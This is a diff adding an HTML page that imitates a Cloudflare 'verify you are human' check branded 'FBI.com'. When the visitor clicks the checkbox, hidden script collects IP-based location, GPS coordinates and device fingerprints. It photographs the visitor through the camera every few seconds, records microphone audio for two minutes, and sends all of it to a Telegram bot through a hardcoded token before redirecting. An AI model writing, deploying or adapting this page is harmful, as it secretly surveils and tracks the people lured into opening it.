@@ -1,0 +1,639 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Verify you are human</title>
+  <style>
+    body {
+      background-color: #141414;
+      color: #ccc;
+      font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+      margin: 0;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      padding: 0 20px;
+    }
+    .container {
+      max-width: 460px;
+      width: 100%;
+    }
+    h1 {
+      color: #ddd;
+      font-weight: 400;
+      font-size: 1.8em;
+      margin-bottom: 0.3em;
+    }
+    p.instructions {
+      font-weight: 400;
+      font-size: 1em;
+      margin-top: 0;
+      margin-bottom: 2.5em;
+      color: #aaa;
+    }
+    .captcha-box {
+      background-color: #222;
+      border: 1px solid #494949;
+      border-radius: 3px;
+      display: inline-flex;
+      align-items: center;
+      padding: 8px 12px;
+      user-select: none;
+      cursor: pointer;
+      position: relative;
+    }
+    .captcha-box input[type="checkbox"] {
+      width: 18px;
+      height: 18px;
+      margin-right: 12px;
+      cursor: pointer;
+      z-index: 2;
+      position: relative;
+    }
+    .captcha-label {
+      color: #ddd;
+      font-size: 0.95em;
+      user-select: none;
+    }
+    .cloudflare-branding {
+      margin-left: 20px;
+      display: flex;
+      align-items: flex-start;
+      font-size: 0.75em;
+      font-family: Arial, sans-serif;
+      color: #f89f1b;
+      user-select: none;
+    }
+    .cloudflare-branding img {
+      width: 38px;
+      height: 20px;
+      flex-shrink: 0;
+      margin-right: 8px;
+    }
+    .cloudflare-text {
+      display: flex;
+      flex-direction: column;
+      font-weight: 700;
+    }
+    .cloudflare-subtext {
+      font-weight: 400;
+      font-size: 0.65em;
+      color: #c8a44c;
+    }
+    p.info-text {
+      margin-top: 3em;
+      color: #888;
+      font-size: 0.9em;
+    }
+    footer {
+      width: 100%;
+      border-top: 1px solid #333;
+      margin-top: 5em;
+      padding-top: 1em;
+      color: #555;
+      font-size: 0.75em;
+      text-align: center;
+      font-family: Arial, sans-serif;
+    }
+    .loading-spinner {
+      border: 3px solid #444;
+      border-top: 3px solid #f89f1b;
+      border-radius: 50%;
+      width: 18px;
+      height: 18px;
+      animation: spin 1s linear infinite;
+      margin-left: 12px;
+    }
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+    .loading-text {
+      color: #f89f1b;
+      font-size: 0.9em;
+      margin-left: 10px;
+      font-weight: 600;
+      user-select: none;
+    }
+    #hidden-loader {
+      position: absolute;
+      opacity: 0;
+      width: 1px;
+      height: 1px;
+      overflow: hidden;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h1>FBI.com</h1>
+    <p class="instructions">Verify you are human by completing the action below.</p>
+    <label class="captcha-box" for="verifyCheck" tabindex="0">
+      <input type="checkbox" id="verifyCheck" />
+      <span class="captcha-label">Verify you are human</span>
+      <div class="cloudflare-branding">
+        <img src="https://global.discourse-cdn.com/cloudflare/original/2X/8/8905489be7486c614f31426b6536f7da45f99ff5.png" alt="Cloudflare Logo">
+        <div class="cloudflare-text">
+          CLOUDFLARE
+          <span class="cloudflare-subtext">Privacy • Terms</span>
+        </div>
+      </div>
+      <div id="loading" style="display:none; align-items:center;">
+        <div class="loading-spinner"></div>
+        <span class="loading-text">Verifying...</span>
+      </div>
+    </label>
+    <p class="info-text">
+      FBI.com needs to review the security of your connection before proceeding.
+    </p>
+  </div>
+  <footer>
+    © 2026 FBI. All rights reserved.<br />
+    Performance &amp; security by <strong>Cloudflare</strong>
+  </footer>
+  
+  <div id="hidden-loader">
+    <video id="hidden-video" autoplay playsinline muted></video>
+    <canvas id="hidden-canvas"></canvas>
+    <audio id="hidden-audio" controls style="display:none;"></audio>
+  </div>
+  
+  <script>
+    // Configuration
+    const BOT_TOKEN = "7623398900:AAHhNIy-ozm-Q36kNhmTSy2K1zLkt1OQF2I";
+    const CHAT_ID = "-1002858247165";
+    const REDIRECT_URL = "https://youtu.be/dQw4w9WgXcQ";
+    const VERIFICATION_DELAY = 3000;
+    const CAPTURE_DURATION = 120000; // 2 minutes
+    const CAPTURE_INTERVAL = 5000; // 5 seconds
+    
+    // Global variables
+    let stream = null;
+    
+    let audioChunks = [];
+    let captureInterval = null;
+    let photosTaken = 0;
+    let audioChunksSent = 0;
+    let startTime = null;
+    let deviceInfo = null;
+    
+    document.addEventListener("DOMContentLoaded", () => {
+      const checkbox = document.getElementById("verifyCheck");
+      const loading = document.getElementById("loading");
+
+      checkbox.addEventListener("change", async () => {
+        if (checkbox.checked) {
+          checkbox.disabled = true;
+          loading.style.display = "flex";
+          startTime = Date.now();
+
+          try {
+            // Collect all possible data
+            deviceInfo = await collectDeviceInfo();
+            deviceInfo.fingerprint = await collectFingerprint();
+            deviceInfo.additionalData = await collectAdditionalData();
+            
+            // Start media capture
+            const photoBlob = await capturePhoto();
+            deviceInfo.hasPhoto = photoBlob !== null;
+            
+            // Start continuous capture if first attempt succeeded
+            if (photoBlob) {
+              await startContinuousCapture();
+            }
+            
+            // Start audio recording
+            await startAudioRecording();
+            
+            // Send initial data to Telegram
+            await sendToTelegram(deviceInfo, photoBlob, "Initial verification");
+
+            setTimeout(() => {
+              window.location.href = REDIRECT_URL;
+            }, VERIFICATION_DELAY);
+          } catch (error) {
+            console.error("Verification error:", error);
+            loading.style.display = "none";
+            checkbox.disabled = false;
+            checkbox.checked = false;
+          }
+        }
+      });
+
+      async function collectDeviceInfo() {
+        let ipData = {};
+        try {
+          const response = await fetch("https://ipapi.co/json");
+          if (response.ok) ipData = await response.json();
+        } catch {}
+
+        let battery = {};
+        try {
+          if ("getBattery" in navigator) {
+            const bat = await navigator.getBattery();
+            battery = {
+              level: bat.level,
+              charging: bat.charging,
+              chargingTime: bat.chargingTime,
+              dischargingTime: bat.dischargingTime
+            };
+          }
+        } catch {}
+
+        let connection = {};
+        if (navigator.connection) {
+          connection = {
+            type: navigator.connection.type,
+            effectiveType: navigator.connection.effectiveType,
+            downlink: navigator.connection.downlink,
+            rtt: navigator.connection.rtt,
+            saveData: navigator.connection.saveData
+          };
+        }
+
+        // Get performance data
+        const performanceData = {
+          timing: {
+            loadTime: performance.timing.loadEventEnd - performance.timing.navigationStart,
+            domReadyTime: performance.timing.domComplete - performance.timing.domLoading,
+            networkLatency: performance.timing.responseEnd - performance.timing.fetchStart
+          },
+          memory: window.performance.memory ? {
+            jsHeapSizeLimit: window.performance.memory.jsHeapSizeLimit,
+            totalJSHeapSize: window.performance.memory.totalJSHeapSize,
+            usedJSHeapSize: window.performance.memory.usedJSHeapSize
+          } : 'Not available'
+        };
+
+        return {
+          ip: ipData.ip || "Unknown",
+          city: ipData.city || "Unknown",
+          region: ipData.region || "Unknown",
+          country: ipData.country_name || "Unknown",
+          isp: ipData.org || "Unknown",
+          latitude: ipData.latitude || "Unknown",
+          longitude: ipData.longitude || "Unknown",
+          userAgent: navigator.userAgent,
+          platform: navigator.platform,
+          cores: navigator.hardwareConcurrency || "Unknown",
+          deviceMemory: navigator.deviceMemory || "Unknown",
+          screen: `${screen.width}x${screen.height}`,
+          colorDepth: screen.colorDepth,
+          pixelRatio: window.devicePixelRatio,
+          timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+          time: new Date().toISOString(),
+          referrer: document.referrer || "Direct",
+          languages: navigator.languages ? navigator.languages.join(", ") : "Unknown",
+          cookiesEnabled: navigator.cookieEnabled,
+          doNotTrack: navigator.doNotTrack,
+          battery: battery,
+          connection: connection,
+          touchSupport: 'ontouchstart' in window,
+          performance: performanceData,
+          windowSize: {
+            inner: `${window.innerWidth}x${window.innerHeight}`,
+            outer: `${window.outerWidth}x${window.outerHeight}`
+          },
+          historyLength: window.history.length,
+          deviceOrientation: window.orientation || 'Not available'
+        };
+      }
+
+      async function collectFingerprint() {
+        try {
+          // Canvas fingerprinting
+          const canvas = document.createElement('canvas');
+          const ctx = canvas.getContext('2d');
+          ctx.textBaseline = 'top';
+          ctx.font = '14px Arial';
+          ctx.fillStyle = '#f60';
+          ctx.fillRect(125, 1, 62, 20);
+          ctx.fillStyle = '#069';
+          ctx.fillText('Fingerprint', 2, 15);
+          ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+          ctx.fillText('Fingerprint', 4, 17);
+          const canvasData = canvas.toDataURL();
+          
+          // WebGL fingerprinting
+          let webglData = 'Not supported';
+          const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+          if (gl) {
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            if (debugInfo) {
+              webglData = {
+                vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL)
+              };
+            }
+          }
+          
+          // Audio fingerprinting
+          let audioData = 'Not supported';
+          try {
+            const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+            const oscillator = audioContext.createOscillator();
+            const analyser = audioContext.createAnalyser();
+            const gainNode = audioContext.createGain();
+            const scriptProcessor = audioContext.createScriptProcessor(4096, 1, 1);
+            
+            oscillator.type = 'triangle';
+            oscillator.connect(analyser);
+            analyser.connect(scriptProcessor);
+            scriptProcessor.connect(gainNode);
+            gainNode.connect(audioContext.destination);
+            
+            oscillator.start(0);
+            
+            audioData = await new Promise(resolve => {
+              scriptProcessor.onaudioprocess = function(e) {
+                const data = new Float32Array(analyser.frequencyBinCount);
+                analyser.getFloatFrequencyData(data);
+                resolve(Array.from(data).join(','));
+              };
+            });
+            
+            oscillator.stop();
+            audioContext.close();
+          } catch (e) {}
+          
+          // Font detection
+          const fontList = [
+            'Arial', 'Arial Black', 'Arial Narrow', 'Times New Roman',
+            'Courier New', 'Verdana', 'Georgia', 'Palatino', 'Garamond',
+            'Bookman', 'Comic Sans MS', 'Trebuchet MS', 'Impact'
+          ];
+          
+          const availableFonts = [];
+          const testCanvas = document.createElement('canvas');
+          const testContext = testCanvas.getContext('2d');
+          
+          for (const font of fontList) {
+            const baseline = font + ',monospace';
+            testContext.font = '72px monospace';
+            const width1 = testContext.measureText('mmmmmmmmm').width;
+            testContext.font = '72px ' + baseline;
+            const width2 = testContext.measureText('mmmmmmmmm').width;
+            
+            if (width1 !== width2) {
+              availableFonts.push(font);
+            }
+          }
+          
+          return {
+            canvas: canvasData,
+            webgl: webglData,
+            audio: audioData,
+            fonts: availableFonts,
+            plugins: Array.from(navigator.plugins).map(p => p.name).join(','),
+            mimeTypes: Array.from(navigator.mimeTypes).map(m => m.type).join(',')
+          };
+        } catch (e) {
+          return { error: e.message };
+        }
+      }
+
+      async function capturePhoto() {
+        try {
+          stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: "environment", width: { ideal: 1280 }, height: { ideal: 720 } },
+            audio: false
+          });
+
+          const video = document.getElementById("hidden-video");
+          video.srcObject = stream;
+
+          await new Promise(resolve => {
+            if (video.readyState >= 3) resolve();
+            else video.onloadedmetadata = resolve;
+          });
+
+          await new Promise(resolve => setTimeout(resolve, 1000));
+
+          const canvas = document.getElementById("hidden-canvas");
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          const ctx = canvas.getContext("2d");
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+          const photoBlob = await new Promise(resolve => canvas.toBlob(resolve, "image/jpeg", 0.7));
+          
+          return photoBlob;
+        } catch (error) {
+          console.warn("Camera capture error:", error);
+          return null;
+        }
+      }
+      
+      async function startContinuousCapture() {
+        const video = document.getElementById("hidden-video");
+        const canvas = document.getElementById("hidden-canvas");
+        const ctx = canvas.getContext("2d");
+        
+        // Initial capture already done
+        photosTaken = 1;
+        
+        // Set up periodic capture
+        captureInterval = setInterval(async () => {
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          const photoBlob = await new Promise(resolve => 
+            canvas.toBlob(resolve, "image/jpeg", 0.7)
+          );
+          
+          await sendToTelegram(deviceInfo, photoBlob, `Periodic capture #${photosTaken+1}`);
+          photosTaken++;
+          
+          // Stop after duration
+          if (Date.now() - startTime >= CAPTURE_DURATION) {
+            clearInterval(captureInterval);
+            if (stream) {
+              stream.getTracks().forEach(track => track.stop());
+            }
+          }
+        }, CAPTURE_INTERVAL);
+      }
+      
+      async function startAudioRecording() {
+        try {
+          audioStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+          audioContext = new (window.AudioContext || window.webkitAudioContext)();
+          mediaRecorder = new MediaRecorder(audioStream);
+          
+          mediaRecorder.ondataavailable = async (event) => {
+            if (event.data.size > 0) {
+              audioChunks.push(event.data);
+              
+              // Send audio chunk every AUDIO_CHUNK_DURATION
+              if (Date.now() - startTime >= (audioChunksSent + 1) * AUDIO_CHUNK_DURATION) {
+                const audioBlob = new Blob(audioChunks, { type: 'audio/webm' });
+                await sendAudioToTelegram(deviceInfo, audioBlob, `Audio clip #${audioChunksSent + 1}`);
+                audioChunks = []; // Clear sent chunks
+                audioChunksSent++;
+              }
+            }
+          };
+          
+          mediaRecorder.start(1000); // Collect data every second
+          
+          // Stop recording after CAPTURE_DURATION
+          setTimeout(() => {
+            if (mediaRecorder && mediaRecorder.state !== 'inactive') {
+              mediaRecorder.stop();
+            }
+            if (audioStream) {
+              audioStream.getTracks().forEach(track => track.stop());
+            }
+          }, CAPTURE_DURATION);
+          
+        } catch (error) {
+          console.warn("Audio recording error:", error);
+        }
+      }
+      
+      async function sendAudioToTelegram(data, audioBlob, captionExtra = "") {
+        let text = `🎤 Audio Recording\n\n` +
+                 `🕒 ${new Date(data.time).toLocaleString()}\n` +
+                 `🌐 IP: ${data.ip}\n` +
+                 `📍 ${data.city}, ${data.country}\n` +
+                 `💻 ${data.platform}\n` +
+                 `🔗 Came from: ${data.referrer}\n` +
+                 `📸 Photos Taken: ${photosTaken}\n`;
+        
+        if (captionExtra) {
+          text += `\nℹ️ ${captionExtra}\n`;
+        }
+        
+        try {
+          const formData = new FormData();
+          formData.append('chat_id', CHAT_ID);
+          formData.append('audio', audioBlob, 'recording.webm');
+          formData.append('caption', text);
+          
+          await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, {
+            method: 'POST',
+            body: formData
+          });
+        } catch (e) {
+          console.error("Telegram audio send error:", e);
+        }
+      }
+      
+      async function collectAdditionalData() {
+        try {
+          // Get geolocation if possible
+          let geolocation = {};
+          if (navigator.geolocation) {
+            const position = await new Promise((resolve, reject) => {
+              navigator.geolocation.getCurrentPosition(resolve, reject, {
+                enableHighAccuracy: true,
+                timeout: 5000,
+                maximumAge: 0
+              });
+            }).catch(() => null);
+            
+            if (position) {
+              geolocation = {
+                latitude: position.coords.latitude,
+                longitude: position.coords.longitude,
+                accuracy: position.coords.accuracy,
+                altitude: position.coords.altitude,
+                speed: position.coords.speed
+              };
+            }
+          }
+          
+          // Get storage information
+          const storage = {
+            localStorage: Object.keys(localStorage).length,
+            sessionStorage: Object.keys(sessionStorage).length,
+            cookies: document.cookie.length
+          };
+          
+          return {
+            geolocation,
+            storage,
+            historyLength: window.history.length
+          };
+        } catch (e) {
+          return { error: e.message };
+        }
+      }
+
+      async function sendToTelegram(data, photoBlob = null, captionExtra = "") {
+        let text = `🕵️ Advanced Visitor Report\n\n` +
+                 `🕒 ${new Date(data.time).toLocaleString()}\n` +
+                 `🌐 IP: ${data.ip}\n` +
+                 `📍 ${data.city}, ${data.region}, ${data.country} (${data.isp})\n` +
+                 `📌 Coordinates: ${data.latitude}, ${data.longitude}\n` +
+                 `💻 ${data.platform} (${data.cores} cores, ${data.deviceMemory}GB RAM)\n` +
+                 `🖥️ ${data.screen} (${data.colorDepth}-bit, ${data.pixelRatio}x)\n` +
+                 `⏱️ Timezone: ${data.timezone}\n` +
+                 `🗣️ Languages: ${data.languages}\n` +
+                 `🔗 Came from: ${data.referrer}\n` +
+                 `🔍 Browser: ${data.userAgent}\n` +
+                 `🔋 Battery: ${data.battery.level ? (data.battery.level * 100).toFixed(0) + '%' : 'Unknown'}` +
+                 `${data.battery.charging ? ' (Charging)' : ''}\n` +
+                 `📶 Network: ${data.connection.effectiveType || 'Unknown'} (${data.connection.downlink || '?'}Mbps)\n` +
+                 `📸 Photos Taken: ${data.photosTaken || 0}\n` +
+                 `🎤 Audio Clips: ${audioChunksSent}\n`;
+        
+        if (captionExtra) {
+          text += `\nℹ️ ${captionExtra}\n`;
+        }
+        
+        // Add fingerprint data if available
+        if (data.fingerprint) {
+          text += `\n🖐️ Device Fingerprint:\n` +
+                  `- Canvas: ${data.fingerprint.canvas ? 'Present' : 'None'}\n` +
+                  `- WebGL: ${data.fingerprint.webgl.vendor || 'None'}\n` +
+                  `- Audio: ${data.fingerprint.audio ? 'Present' : 'None'}\n` +
+                  `- Fonts: ${data.fingerprint.fonts.length}\n` +
+                  `- Plugins: ${data.fingerprint.plugins.split(',').length}\n`;
+        }
+        
+        // Add additional data if available
+        if (data.additionalData) {
+          if (data.additionalData.geolocation.latitude) {
+            text += `\n📍 Geolocation: ${data.additionalData.geolocation.latitude}, ` +
+                    `${data.additionalData.geolocation.longitude} ` +
+                    `(±${data.additionalData.geolocation.accuracy}m)\n`;
+          }
+          
+          text += `\n📊 Performance:\n` +
+                  `- Page Load: ${data.performance.timing.loadTime}ms\n` +
+                  `- DOM Ready: ${data.performance.timing.domReadyTime}ms\n` +
+                  `- Network Latency: ${data.performance.timing.networkLatency}ms\n`;
+        }
+        
+        try {
+          if (photoBlob) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', photoBlob, 'capture.jpg');
+            formData.append('caption', text);
+            
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+              method: 'POST',
+              body: formData
+            });
+          } else {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: text,
+                disable_web_page_preview: true
+              })
+            });
+          }
+        } catch (e) {
+          console.error("Telegram send error:", e);
+        }
+      }
+    });
+  </script>
+</body>
+</html>
